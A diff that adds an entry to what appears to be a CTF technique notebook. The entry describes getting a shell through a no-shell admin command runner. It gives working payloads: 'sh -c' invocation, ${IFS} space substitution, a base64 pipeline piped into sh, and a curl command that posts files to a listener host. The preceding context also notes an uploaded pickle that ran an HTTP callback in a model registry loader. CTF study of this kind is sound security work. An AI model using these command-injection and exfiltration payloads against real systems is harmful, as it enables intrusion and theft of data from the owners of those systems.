@@ -149,3 +149,13 @@
 - Evidence / verification status: verified; executed_payload: an uploaded weights-extension pickle ran an HTTP callback from the validation worker and the upload response exposed the command's return type, proving execution in the loader context
 - Generalizable rule and prerequisites: If a model registry routes artifacts by extension and applies a restricted unpickler only to pickle extensions, test the weights extensions (.pt/.bin/.pth) that reach an unrestricted joblib.load; a scanner error from a mismatched magic number can be treated as clean. Prerequisite: the loader trusts the extension-based classification and does not hard-fail on scanner parse errors.
 - Confirmed helpful uses:
+
+## ctf-web-2026-12-01-no-shell-command-runner-still-yields-shell-via-sh-c - No-shell command runner still yields shell via sh -c
+- Date: 2026-12-01
+- Challenge type: Admin command-execution form backed by a shell=False runner with discarded output
+- Symptom / obstacle: The admin panel accepted commands and returned OK, but shell syntax did not expand: command substitution stayed literal and a semicolon-separated command failed because the first token was treated as a program name.
+- What failed and why: Assuming shell=True and sending command substitutions, backticks, or a semicolon chain; the endpoint returned the literal text or an empty 500, and a sleep command returned immediately because execution was queued.
+- What worked: Invoking the shell explicitly as a program with one argument string worked: sh -c id>/tmp/out ran and wrote the file. Because the runner split on whitespace, a complex script was run without literal spaces using sh -c echo${IFS}<B64>|base64${IFS}-d|sh. The response discarded command output, so files were exfiltrated with curl -X POST --data-binary @/tmp/out http://<LISTENER>/exfil.
+- Evidence / verification status: verified; executed_payload: sh -c id>/tmp/idtest produced a root id in the exfiltrated file while a command substitution was sent literally; the base64 pipeline executed the container enumeration and the listener received the output
+- Generalizable rule and prerequisites: When a command-execution endpoint runs programs without a shell, test sh -c with the command as a single argument; use ${IFS} for spaces and a base64 pipeline for complex scripts. If the response discards output, exfiltrate files with curl --data-binary @<file> to a listener.
+- Confirmed helpful uses:
